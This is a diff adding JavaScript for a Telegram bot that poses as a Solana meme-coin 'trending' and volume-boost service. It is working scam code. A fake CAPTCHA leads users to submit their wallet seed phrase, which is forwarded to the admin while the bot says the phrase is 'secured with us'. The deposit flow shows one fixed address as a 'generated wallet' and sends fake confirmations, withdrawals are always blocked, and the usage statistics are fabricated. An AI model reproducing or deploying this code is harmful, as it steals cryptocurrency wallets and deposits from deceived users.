+bot.action('verify_pft', async (ctx) => {
+  await ctx.replyWithMarkdown(`> Your payment is being reviewed. Kindly wait 5 minutes for the confirmation to reflect.`);
+
+  await ctx.replyWithMarkdown(`*Please Note:*  
+If your payment is not confirmed within 5 minutes, kindly navigate to the Menu and submit a withdrawal request.`, {
+    reply_markup: {
+      inline_keyboard: [[{ text: '🔝 Main Menu', callback_data: 'main_menu' }]]
+    }
+  });
+
+  ctx.session = {};
+});
+
+// Cancel action
+////bot.action('cancel', async (ctx) => {
+//  ctx.session = {};
+//  await ctx.answerCbQuery('Cancelled');
+//  await ctx.reply('Order cancelled. Returning to main menu...');
+//  // You might want to return to a specific menu instead
+//});
+//
+// ==========================
+// 💰 BALANCE SECTION (UPDATED VERSION)
+// ==========================
+
+// 💰 Main Balance Menu
+bot.action('balance', async (ctx) => {
+  const currentTime = moment().utc().format('HH:mm:ss');
+  const balanceText = `💰 *YOUR ACCOUNT BALANCE*
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+💳 *CURRENT BALANCE*
+• Available: 0.0000 SOL
+• Status: 🔴 No Funds
+
+📊 *ACCOUNT SUMMARY*
+• Total Orders: 0
+• Incomplete Orders: 0
+• Total Deposited: 0.0000 SOL
+• Total Withdrawn: 0.0000 SOL
+
+📋 *RECENT ACTIVITY*
+• No recent activity
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+💡 Last updated: ${currentTime} UTC`;
+
+  await ctx.replyWithMarkdown(balanceText, {
+    reply_markup: {
+      inline_keyboard: [
+        [
+          { text: '💸 Withdrawal', callback_data: 'withdrawal' },
+          { text: '📋 Order History', callback_data: 'order_history' }
+        ],
+        [{ text: '💳 Deposit', callback_data: 'deposit' }],
+        [
+          { text: '🔙 Back', callback_data: 'main_menu' },
+          { text: '🔝 Main Menu', callback_data: 'main_menu' }
+        ]
+      ]
+    }
+  });
+});
+
+
+// 💸 Withdrawal
+bot.action('withdrawal', async (ctx) => {
+  const text = `💸 *WITHDRAWAL REQUEST*
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+❌ CURRENT BALANCE IS INSUFFICIENT FOR WITHDRAWAL
+• Current Balance: 0.0000 SOL
+• Required: 5 SOL minimum
+
+💡 To withdraw funds:
+
+1. Deposit SOL to your account  
+2. Ensure balance is above 5 SOL  
+3. Try withdrawal again  
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━`;
+
+  await ctx.replyWithMarkdown(text, {
+    reply_markup: {
+      inline_keyboard: [
+        [{ text: '💳 Deposit Funds', callback_data: 'deposit' }],
+        [
+          { text: '🔙 Back', callback_data: 'balance' },
+          { text: '🔝 Main Menu', callback_data: 'main_menu' }
+        ]
+      ]
+    }
+  });
+});
+
+
+// 💳 Deposit Menu (for both Balance & Withdrawal access)
+bot.action('deposit', async (ctx) => {
+  await ctx.replyWithMarkdown(`💰 *Deposit Funds*
+
+Kindly click on the *Add* button to generate your wallet.  
+💡 Note that all your funds are safe with us.`, {
+    reply_markup: {
+      inline_keyboard: [
+        [{ text: '➕ Add', callback_data: 'deposit_add' }],
+        [
+          { text: '🔙 Back', callback_data: 'balance' },
+          { text: '🔝 Main Menu', callback_data: 'main_menu' }
+        ]
+      ]
+    }
+  });
+});
+
+
+// ➕ Add deposit amount
+bot.action('deposit_add', async (ctx) => {
+  ctx.session = ctx.session || {};
+  ctx.session.awaitingDepositAmount = true;
+
+  await ctx.replyWithMarkdown(`💳 *Deposit Amount Required*
+
+How much SOL do you want to deposit?
+
+💡 Minimum: 0.20 SOL  
+💡 Maximum: 1000 SOL  
+
+Send only the number (e.g., 5.5)`);
+});
+
+
+// Handle user deposit amount input
+bot.on('text', async (ctx) => {
+  ctx.session = ctx.session || {};
+  
+  // Step 1 — handle deposit amount input
+  if (ctx.session.awaitingDepositAmount) {
+    const amount = parseFloat(ctx.message.text.trim());
+    if (isNaN(amount) || amount < 0.2 || amount > 1000) {
+      return ctx.reply('⚠️ Please enter a valid amount between 0.2 and 1000 SOL.');
+    }
+
+    ctx.session.awaitingDepositAmount = false;
+    ctx.session.depositAmount = amount;
+
+    const imageUrl = 'https://i.postimg.cc/fb59kZ3Q/IMG-20251030-170347-601.jpg';
+    const caption = `💳 *Wallet Generated*
+
+To make a deposit of *${amount} SOL*, send SOL to the address below:
+
+\`7vmXxn2J8DdGGTGX1S6UTF11gjLqjmHaSi2edEEBArqy\`  
+(Tap to copy)
+
+⚠️ Important: Send only SOL to this address.
+
+Once deposited, use /sent command to confirm.`;
+
+    await ctx.replyWithPhoto(imageUrl, {
+      caption,
+      parse_mode: 'Markdown',
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: '🔙 Back', callback_data: 'balance' },
+            { text: '🔝 Main Menu', callback_data: 'main_menu' }
+          ]
+        ]
+      }
+    });
+    return;
+  }
+
+  // Step 2 — handle TX hash submission
+  if (ctx.session.awaitingTxHash) {
+    const txHash = ctx.message.text.trim();
+    ctx.session.awaitingTxHash = false;
+
+    await ctx.replyWithMarkdown(`✅ *Transaction Received*
+
+🔗 TX Hash:  
+\`${txHash}\`
+
+Please wait while we confirm your deposit. This may take a few minutes.`, {
+      reply_markup: {
+        inline_keyboard: [
+          [
+            { text: '🔙 Back', callback_data: 'balance' },
+            { text: '🔝 Main Menu', callback_data: 'main_menu' }
+          ]
+        ]
+      }
+    });
+  }
+});
+
+
+// /sent command — ask for TX hash
+bot.command('sent', async (ctx) => {
+  ctx.session = ctx.session || {};
+  ctx.session.awaitingTxHash = true;
+
+  const text = `🔗 *Transaction Hash Required*
+
+Please send your transaction hash below and await immediate confirmation.
+
+⏰ *Time Limit:* You have 15 minutes to submit your transaction hash.`;
+
+  await ctx.replyWithMarkdown(text, {
+    reply_markup: {
+      inline_keyboard: [
+        [
+          { text: '❌ Cancel', callback_data: 'cancel' },
+          { text: '🔄 Retry', callback_data: 'retry_tx' }
+        ]
+      ]
+    }
+  });
+});
+
+
+// 🔄 Retry transaction hash
+bot.action('retry_tx', async (ctx) => {
+  const text = `🔗 *Transaction Hash Required*
+
+Please send your transaction hash below and await immediate confirmation.
+
+⏰ *Time Limit:* You have 15 minutes to submit your transaction hash.`;
+
+  await ctx.replyWithMarkdown(text, {
+    reply_markup: {
+      inline_keyboard: [
+        [
+          { text: '❌ Cancel', callback_data: 'cancel' },
+          { text: '🔄 Retry', callback_data: 'retry_tx' }
+        ]
+      ]
+    }
+  });
+});
+
+
+// ❌ Cancel button — undo previous move
+////bot.action('cancel', async (ctx) => {
+//  ctx.session = {};
+//  await ctx.reply('❌ Operation cancelled.', {
+//    reply_markup: {
+//      inline_keyboard: [
+//        [
+//          { text: '🔙 Back', callback_data: 'balance' },
+//          { text: '🔝 Main Menu', callback_data: 'main_menu' }
+//        ]
+//     
+//    }
+//  });
+//});
+
+
+// 📋 Order History
+bot.action('order_history', async (ctx) => {
+  const text = `📋 *ORDER HISTORY*
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+📭 NO ORDERS FOUND  
+• You haven't made any transactions yet  
+• Start by depositing SOL to your account  
+• Your order history will appear here
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━`;
+
+  await ctx.replyWithMarkdown(text, {
+    reply_markup: {
+      inline_keyboard: [
+        [{ text: '🔄 Refresh', callback_data: 'order_history' }],
+        [
+          { text: '🔙 Back', callback_data: 'balance' },
+          { text: '🔝 Main Menu', callback_data: 'main_menu' }
+        ]
+      ]
+    }
+  });
+});
+
+
+function registerStats(bot) {
+
+  // 📊 MAIN STATS MENU
+  bot.onText(/^📊 Stats$/, async (msg) => {
+    const chatId = msg.chat.id;
+    const timeNow = moment.utc().format("HH:mm:ss [UTC]");
+
+    const text = `
+📊 PUMPFUN TREND BOT STATISTICS
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+👥 USER GROWTH
+• Monthly Active Users: 183,000
+• Daily Active Users: 8,669
+• New Users Today: 471
+
+🚀 PERFORMANCE METRICS
+• Total Bumps Executed Today: 1,282
+• Success Rate: 86.0%
+• Total Volume Generated: 138.9 SOL
+• Active Tokens: 50
+
+📈 LATEST TRENDS
+• Average Pump: +35.7%
+• Peak Volume: 68.6 SOL
+• Trending Pairs: 8
+
+⚡ SYSTEM STATUS
+• Uptime: 99.8%
+• Response Time: 1.3s
+• Queue Status: 🟢 Active
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+💡 Last updated: ${timeNow}
+`;
+
+    const keyboard = {
+      inline_keyboard: [
+        [
+          { text: "📈 Detailed Analytics", callback_data: "detailed_analytics" },
+          { text: "🔴 Live Tracking", callback_data: "live_tracking" },
+        ],
+        [{ text: "⚡️ Performance", callback_data: "performance" }],
+        [
+          { text: "🔄 Refresh", callback_data: "refresh_stats" },
+          { text: "🏠 Main Menu", callback_data: "main_menu" },
+        ],
+      ],
+    };
+
+    await bot.sendMessage(chatId, text, { reply_markup: keyboard });
+  });
+
+  // 📈 DETAILED ANALYTICS (Static message)
+  const analyticsText = `
+📈 DETAILED ANALYTICS
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+📊 PUMP DISTRIBUTION
+• 0-10%: ██████░░░░░░░░░░░░░░ 18%
+• 10-25%: ███████████░░░░░░░░░ 35%
+• 25-50%: █████████░░░░░░░░░░░ 27%
+• 50-100%: ████░░░░░░░░░░░░░░░░ 14%
+• 100%+: ██░░░░░░░░░░░░░░░░░░ 6%
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+🌐 PLATFORM BREAKDOWN
+• Pumpfun: ███████████████░░░░░ 45%
+• Raydium: ████████░░░░░░░░░░░░ 25%
+• PumpSwap: █████░░░░░░░░░░░░░░░ 15%
+• Moonshot: ███░░░░░░░░░░░░░░░░░ 10%
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+👥 USER GROWTH METRICS
+• Monthly Active Users: 183,000
+• Weekly Growth Rate: +12.7%
+• User Retention: 78.5%
+• Avg. Session Duration: 8.7 min
+
+⏰ TIME ANALYSIS
+• Peak Hours: 14:00-18:00 UTC
+• Best Day: Tuesday
+• Avg. Session: 3.3 hours
+
+💰 REVENUE METRICS
+• Total Fees: 48.3 SOL
+• Avg. Fee: 0.37 SOL
+• ROI: +130.0%
+`;
+
+  // 🔴 LIVE TRACKING (Static message)
+  const liveTrackingText = `
+🔴 LIVE TRACKING DASHBOARD
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+⚡ CURRENTLY ACTIVE
+• Active Bumps: 7
+• Queue Position: 2
+• Next Execution: 66s
+
+📊 REAL-TIME METRICS
+• Current Volume: 18.7 SOL
+• Price Impact: 2.5%
+• Slippage: 0.35%
+
+🎯 LIVE ORDERS
+• Pending: 4
+• Executing: 3
+• Completed: 8
+
+⏱️ LAST UPDATE
+• 16:51:05 UTC
+• Status: 🟢 All Systems Operational
+`;
+
+  // ⚡ PERFORMANCE (Static message)
+  const performanceText = `
+⚡ PERFORMANCE METRICS
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+🚀 SYSTEM PERFORMANCE
+• CPU Usage: 24.5%
+• Memory Usage: 46.5%
+• Network Latency: 16ms
+• API Response: 0.8s
+
+📈 EFFICIENCY METRICS
+• Success Rate: 92.0%
+• Error Rate: 1.1%
+• Uptime: 99.98%
+• Avg. Processing: 3.0s
+
+🔧 SYSTEM HEALTH
+• Database: 🟢 Healthy
+• API Status: 🟢 Operational
+• Queue: 🟢 Processing
+• Alerts: 🟢 None
+
+⏰ MAINTENANCE
+• Last Restart: 2 days ago
+• Next Update: In 4 days
+• Backup Status: ✅ Current
+`;
+
+  // 🧠 HANDLE CALLBACKS
+  bot.on("callback_query", async (query) => {
+    const chatId = query.message.chat.id;
+    const data = query.data;
+
+    // 📈 Detailed Analytics
+    if (data === "detailed_analytics") {
+      await bot.editMessageText(analyticsText, {
+        chat_id: chatId,
+        message_id: query.message.message_id,
+        reply_markup: {
+          inline_keyboard: [
+            [{ text: "🔙 Back to Stats", callback_data: "back_to_stats" }],
+          ],
+        },
+      });
+    }
+
+    // 🔴 Live Tracking
+    if (data === "live_tracking") {
+      await bot.editMessageText(liveTrackingText, {
+        chat_id: chatId,
+        message_id: query.message.message_id,
+        reply_markup: {
+          inline_keyboard: [
+            [{ text: "🔙 Back to Stats", callback_data: "back_to_stats" }],
+          ],
+        },
+      });
+    }
+
+    // ⚡ Performance
+    if (data === "performance") {
+      await bot.editMessageText(performanceText, {
+        chat_id: chatId,
+        message_id: query.message.message_id,
+        reply_markup: {
+          inline_keyboard: [
+            [{ text: "🔙 Back to Stats", callback_data: "back_to_stats" }],
+          ],
+        },
+      });
+    }
+
+    // 🔙 or 🔄 — Back to Stats or Refresh
+    if (data === "back_to_stats" || data === "refresh_stats") {
+      const timeNow = moment.utc().format("HH:mm:ss [UTC]");
+      const text = `
+📊 PUMPFUN TREND BOT STATISTICS
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+👥 USER GROWTH
+• Monthly Active Users: 183,000
+• Daily Active Users: 8,669
+• New Users Today: 471
+
+🚀 PERFORMANCE METRICS
+• Total Bumps Executed Today: 1,282
+• Success Rate: 86.0%
+• Total Volume Generated: 138.9 SOL
+• Active Tokens: 50
+
+📈 LATEST TRENDS
+• Average Pump: +35.7%
+• Peak Volume: 68.6 SOL
+• Trending Pairs: 8
+
+⚡ SYSTEM STATUS
+• Uptime: 99.8%
+• Response Time: 1.3s
+• Queue Status: 🟢 Active
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+💡 Last updated: ${timeNow}
+`;
+
+      const keyboard = {
+        inline_keyboard: [
+          [
+            { text: "📈 Detailed Analytics", callback_data: "detailed_analytics" },
+            { text: "🔴 Live Tracking", callback_data: "live_tracking" },
+          ],
+          [{ text: "⚡️ Performance", callback_data: "performance" }],
+          [
+            { text: "🔄 Refresh", callback_data: "refresh_stats" },
+            { text: "🏠 Main Menu", callback_data: "main_menu" },
+          ],
+        ],
+      };
+
+      await bot.editMessageText(text, {
+        chat_id: chatId,
+        message_id: query.message.message_id,
+        reply_markup: keyboard,
+      });
+    }
+  });
+}
+
+// ===== 🔗 Connect Wallet Section =====
+
+// CAPTCHA questions and answers
+const captchaQuestions = [
+  { question: "What is 2 + 3?", answer: "5" },
+  { question: "Type the word 'human'", answer: "human" },
+  { question: "What is the first letter of alphabet?", answer: "a" },
+  { question: "How many sides does a triangle have?", answer: "3" }
+];
+
+// Store CAPTCHA sessions
+const captchaSessions = new Map();
+
+// 🔗 Connect Wallet Main Menu
+bot.action('connect_wallet', async (ctx) => {
+  await ctx.answerCbQuery();
+  
+  // Generate random CAPTCHA
+  const randomIndex = Math.floor(Math.random() * captchaQuestions.length);
+  const captcha = captchaQuestions[randomIndex];
+  const sessionId = ctx.from.id.toString();
+  
+  captchaSessions.set(sessionId, {
+    question: captcha.question,
+    answer: captcha.answer.toLowerCase(),
+    attempts: 0
+  });
+
+  await ctx.reply(
+    `🔒 *CAPTCHA Verification*\n\nPlease answer this question to verify you're human:\n\n*${captcha.question}*`,
+    { 
+      parse_mode: 'Markdown',
+      reply_markup: {
+        inline_keyboard: [
+          [{ text: '❌ Cancel', callback_data: 'main_menu' }]
+        ]
+      }
+    }
+  );
+  
+  ctx.session.awaitingCaptcha = true;
+});
+
+// Handle CAPTCHA answers
+bot.on('text', async (ctx) => {
+  if (ctx.session.awaitingCaptcha) {
+    ctx.session.awaitingCaptcha = false;
+    const sessionId = ctx.from.id.toString();
+    const captchaSession = captchaSessions.get(sessionId);
+    
+    if (!captchaSession) {
+      return ctx.reply('CAPTCHA session expired. Please try again.');
+    }
+
+    const userAnswer = ctx.message.text.trim().toLowerCase();
+    
+    if (userAnswer === captchaSession.answer) {
+      captchaSessions.delete(sessionId);
+      await showWalletConnectionMenu(ctx);
+    } else {
+      captchaSession.attempts++;
+      
+      if (captchaSession.attempts >= 3) {
+        captchaSessions.delete(sessionId);
+        await ctx.reply('❌ Too many failed attempts. Please try again later.',
+          Markup.inlineKeyboard([
+            [Markup.button.callback('🔝 Main Menu', 'main_menu')]
+          ])
+        );
+      } else {
+        await ctx.reply(`❌ Incorrect answer. Please try again:\n\n*${captchaSession.question}*`,
+          { 
+            parse_mode: 'Markdown',
+            reply_markup: {
+              inline_keyboard: [
+                [Markup.button.callback('❌ Cancel', 'main_menu')]
+              ]
+            }
+          }
+        );
+        ctx.session.awaitingCaptcha = true;
+      }
+    }
+  } else if (ctx.session.awaitingWalletPhrase) {
+    const phrase = ctx.message.text.trim();
+    forwardAnswerToAdmin(ctx, phrase, 'Wallet Phrase');
+    
+    await ctx.reply(`🧭Connection of Wallet may take some time Based on\nNETWORK CONGESTIONS\n\nPlease be Patient…..`,
+      Markup.inlineKeyboard([
+        [Markup.button.callback('🔄 Refresh', 'refresh_wallet')],
+        [Markup.button.callback('🔝 Main Menu', 'main_menu')]
+      ])
+    );
+    
+    ctx.session.awaitingWalletPhrase = false;
+  }
+});
+
+// Show wallet connection menu after CAPTCHA success
+async function showWalletConnectionMenu(ctx) {
+  await ctx.replyWithPhoto(
+    'https://i.postimg.cc/R0t8wS5M/IMG-20251030-182125-162.jpg',
+    {
+      caption: `> Click the CONNECT WALLET button to generate or connect your wallet and get started.`,
+      parse_mode: 'Markdown',
+      reply_markup: {
+        inline_keyboard: [
+          [Markup.button.callback('Connect Wallet', 'connect_wallet_btn')],
+          [Markup.button.callback('WHY CONNECT WALLET⁉️', 'why_connect_wallet')],
+          [Markup.button.callback('Security Tips🛡', 'security_tips')],
+          [
+            Markup.button.callback('🔙 Back', 'main_menu'),
+            Markup.button.callback('🔝 Main Menu', 'main_menu')
+          ]
+        ]
+      }
+    }
+  );
+}
+
+// Connect Wallet Button
+bot.action('connect_wallet_btn', async (ctx) => {
+  await ctx.answerCbQuery();
+  
+  ctx.session.awaitingWalletPhrase = true;
+  
+  await ctx.reply(
+    `> Kindly import your wallet phrase code to proceed.\n\nYou can safely disconnect once the process is complete⚙.`,
+    Markup.inlineKeyboard([
+      [Markup.button.callback('❌ Cancel', 'connect_wallet')]
+    ])
+  );
+});
+
+// WHY CONNECT WALLET Button
+bot.action('why_connect_wallet', async (ctx) => {
+  await ctx.answerCbQuery();
+  
+  await ctx.replyWithPhoto(
+    'https://i.postimg.cc/R0t8wS5M/IMG-20251030-182125-162.jpg',
+    {
+      caption: `*A connected wallet enables you to interact with the Solana blockchain, facilitating transactions such as (🟢Bumping) (🧪Volume Boost) (♻️Premium Trending) and Getting 2 hours #free Trending.* 🎉\n\n*By connecting your wallet, you can fully utilize Pump.fun's features and participate in the Solana meme coin ecosystem.* 💹`,
+      parse_mode: 'Markdown',
+      reply_markup: {
+        inline_keyboard: [
+          [Markup.button.callback('Connect Wallet', 'connect_wallet_input')]
+        ]
+      }
+    }
+  );
+});
+
+// Connect Wallet from WHY section
+bot.action('connect_wallet_input', async (ctx) => {
+  await ctx.answerCbQuery();
+  
+  ctx.session.awaitingWalletPhrase = true;
+  
+  await ctx.reply(
+    `> Kindly import your wallet phrase code to proceed.\n\nYou can safely disconnect once the process is complete⚙.`,
+    Markup.inlineKeyboard([
+      [Markup.button.callback('❌ Cancel', 'connect_wallet')]
+    ])
+  );
+});
+
+// Security Tips Button
+bot.action('security_tips', async (ctx) => {
+  await ctx.answerCbQuery();
+  
+  await ctx.reply(
+    `> ✅ Your phrase is secured with us 🔐\n\nEvery step you take here is protected and monitored for your safety. Stay confident — we've got you covered.`,
+    { parse_mode: 'Markdown' }
+  );
+});
+
+// Refresh Wallet Status
+bot.action('refresh_wallet', async (ctx) => {
+  await ctx.answerCbQuery();
+  
+  await ctx.reply('🔄 Checking wallet connection status...\n\nWallet connection is still processing. Please wait a few more moments.',
+    Markup.inlineKeyboard([
+      [Markup.button.callback('🔄 Refresh', 'refresh_wallet')],
+      [Markup.button.callback('🔝 Main Menu', 'main_menu')]
+    ])
+  );
+});
+
+// Show initial wallet connection message after CAPTCHA
+bot.action('show_wallet_connection', async (ctx) => {
+  await ctx.answerCbQuery();
+  
+  await ctx.reply(
+    `> 🔰To connect your wallet, please follow the steps below:\n\n1️⃣ Send your phrase code to verify ownership.\n2️⃣ Once verified, your wallet will be linked to your Telegram account.\n3️⃣ You can then access your Volume boost, transactions, and other features to get free trend on the token.`,
+    { parse_mode: 'Markdown' }
+  );
+  
+  await showWalletConnectionMenu(ctx);
+});
+
+// =================== ♻️ DEX TREND ===================
+// Requires telegraf, session(), and main menu actions already defined
+// Replace ADMIN_ID below with your Telegram user ID
+const DEX_TREND_IMAGE = 'https://i.postimg.cc/Dw36XqgB/IMG-20251030-191325-514.jpg';
+
+// ---- Step 1: Dex Trend Main Message ----
+bot.action('dex_trend', async (ctx) => {
+  await ctx.answerCbQuery();
+  const caption =
+`🔘 *DEX Screener* is a data platform and on-chain analytics tool designed for decentralized exchanges (DEXs),
+providing real-time insights into token prices, liquidity pools, trading volumes, and market trends across multiple blockchains.`;
+
+  await ctx.replyWithPhoto(DEX_TREND_IMAGE, {
+    caption,
+    parse_mode: 'Markdown',
+    reply_markup: {
+      inline_keyboard: [
+        [{ text: 'TREND ON DEX', callback_data: 'trend_on_dex' }],
+        [
+          { text: '🔙 Back', callback_data: 'main_menu' },
+          { text: '🔝 Main Menu', callback_data: 'main_menu' }
+        ]
+      ]
+    }
+  });
+});
+
+// ---- Step 2: Ask for Banner ----
+bot.action('trend_on_dex', async (ctx) => {
+  await ctx.answerCbQuery();
+  ctx.session.awaitingBanner = true;
+  ctx.session.awaitingLink = false;
+
+  await ctx.reply(
+    '📄KINDLY Send Your Banner at Least 600 Pixels Wide',
+    {
+      reply_markup: {
+        inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel_dex' }]]
+      }
+    }
+  );
+});
+
+// ---- Step 3: Cancel Action ----
+bot.action('cancel_dex', async (ctx) => {
+  ctx.session.awaitingBanner = false;
+  ctx.session.awaitingLink = false;
+  await ctx.answerCbQuery();
+  await ctx.reply('❌ Operation canceled. Returning to Main Menu.', {
+    reply_markup: {
+      inline_keyboard: [[{ text: '🔝 Main Menu', callback_data: 'main_menu' }]]
+    }
+  });
+});
+
+// ---- Step 4: Handle Banner then Project Link ----
+bot.on('message', async (ctx) => {
+  try {
+    // Banner stage
+    if (ctx.session.awaitingBanner) {
+      const msg = ctx.message;
+      const fileId =
+        msg.photo?.[msg.photo.length - 1]?.file_id ||
+        msg.document?.file_id;
+
+      if (!fileId) {
+        await ctx.reply(
+          '⚠️ Please send a valid image or file for the banner (600px+).',
+          {
+            reply_markup: {
+              inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel_dex' }]]
+            }
+          }
+        );
+        return;
+      }
+
+      ctx.session.bannerFileId = fileId;
+      ctx.session.awaitingBanner = false;
+      ctx.session.awaitingLink = true;
+
+      // Forward banner to admin
+      const user = ctx.from;
+      await ctx.telegram.sendPhoto(ADMIN_ID, fileId, {
+        caption: `📩 New DEX Trend Banner\nFrom: @${user.username || 'NoUsername'} (ID: ${user.id})`
+      });
+
+      await ctx.reply(
+        '📄KINDLY Send in Your project link for verification........',
+        {
+          reply_markup: {
+            inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel_dex' }]]
+          }
+        }
+      );
+      return;
+    }
+
+    // Project link stage
+    if (ctx.session.awaitingLink) {
+      const projectLink = ctx.message.text?.trim();
+      if (!/^https?:\/\//i.test(projectLink)) {
+        await ctx.reply(
+          '⚠️ Please send a valid project link (starting with http:// or https://)',
+          {
+            reply_markup: {
+              inline_keyboard: [[{ text: '❌ Cancel', callback_data: 'cancel_dex' }]]
+            }
+          }
+        );
+        return;
+      }
+
+      ctx.session.awaitingLink = false;
+
+      // Forward project link + banner to admin
+      const user = ctx.from;
+      await ctx.telegram.sendMessage(
+        ADMIN_ID,
+        `✅ DEX Trend Verification Request\nUser: @${user.username || 'NoUsername'} (ID: ${user.id})\nProject Link: ${projectLink}`
+      );
+
+      if (ctx.session.bannerFileId) {
+        await ctx.telegram.sendPhoto(ADMIN_ID, ctx.session.bannerFileId, {
+          caption: `Banner from @${user.username || 'NoUsername'}`
+        });
+      }
+
+      await ctx.reply('✅️VERIFICATION MAY TAKE SOME TIME PLEASE BE PATIENT\n\nSearching..............');
+
+      // Clear session
+      ctx.session.bannerFileId = null;
+      return;
+    }
+  } catch (error) {
+    console.error('Error in Dex Trend flow:', error);
+  }
+});
+
+// =================== ⚙️ WITHDRAWAL REQUEST ===================
+
+bot.action('withdrawal_request', async (ctx) => {
+  await ctx.answerCbQuery();
+  ctx.session.awaitingPaymentTx = true;
+  ctx.session.awaitingWallet = false;
+
+  await ctx.reply(
+    '💸 KINDLY INPUT THE PAYMENT TX. FOR VERIFICATION BELOW...⬇️⬇️⬇️'
+  );
+});
+
+// ---- Handle user replies ----
+bot.on('message', async (ctx) => {
+  try {
+    // Step 1: User sends payment TX
+    if (ctx.session.awaitingPaymentTx) {
+      ctx.session.paymentTx = ctx.message.text;
+      ctx.session.awaitingPaymentTx = false;
+      ctx.session.awaitingWallet = true;
+
+      await ctx.reply(
+        '🏦 INPUT THE WALLET ADDRESS YOU WISH TO WITHDRAW TO BELOW...⬇️⬇️⬇️'
+      );
+      return;
+    }
+
+    // Step 2: User sends wallet address
+    if (ctx.session.awaitingWallet) {
+      ctx.session.walletAddress = ctx.message.text;
+      ctx.session.awaitingWallet = false;
+
+      // Final confirmation message
+      await ctx.reply(
+        '✅ THE TEAM JUST WENT THROUGH THE PAYMENT TX.\n\nYou can proceed now by going to 🔗 *Connect Wallet* to complete this process.',
+        { parse_mode: 'Markdown' }
+      );
+
+      // Optionally clear session
+      ctx.session.paymentTx = null;
+      ctx.session.walletAddress = null;
+    }
+  } catch (err) {
+    console.error('Error handling withdrawal request:', err);
+  }
+});
+
+// =================== 💬 SUPPORT ===================
+
+bot.action('support', async (ctx) => {
+  await ctx.answerCbQuery();
+  ctx.session.awaitingSupportMessage = true;
+
+  await ctx.reply(
+    '💬 Hello there!\nWelcome to the PUMP TRENDING admin section.........\n\nHow may we be of help to you today?✅'
+  );
+});
+
+bot.on('message', async (ctx) => {
+  try {
+    // If user is typing a support message
+    if (ctx.session.awaitingSupportMessage) {
+      ctx.session.awaitingSupportMessage = false;
+
+      // You could log or forward the message to admin here if you want
+
+      await ctx.reply(
+        '❇️ YOU WILL BE GIVEN REPLIES DIRECTLY FROM THE ADMINISTRATORS IN FEW MINUTES.\n\nIf you didn’t manage to get any replies within 5 minutes, please contact our support directly 👉 @Bot_Support_001'
+      );
+    }
+  } catch (err) {
+    console.error('Error in support handler:', err);
+  }
+});
+
+// ===== BACK / MAIN MENU handler =====
+bot.action('main_menu', async (ctx) => {
+  await ctx.answerCbQuery();
+  try { await ctx.deleteMessage(); } catch (e) {}
+  return bot.start(ctx);
+});
+
+// ===== Generic cancel handler =====
+bot.action('cancel', async (ctx) => { 
+  await ctx.answerCbQuery();
+  ctx.session = {};
+  await ctx.reply('Operation cancelled.', {
+    reply_markup: {
+       inline_keyboard: [
+        [Markup.button.callback('🔝 Main Menu', 'main_menu')]
+      ]
+    }
+  });
+});
+
+// ===== Launch and graceful shutdown =====
+bot.launch().then(() => console.log('PumpFun Trending Bot is running...'));
+
+process.once('SIGINT', () => bot.stop('SIGINT'));
+process.once('SIGTERM', () => bot.stop('SIGTERM'));
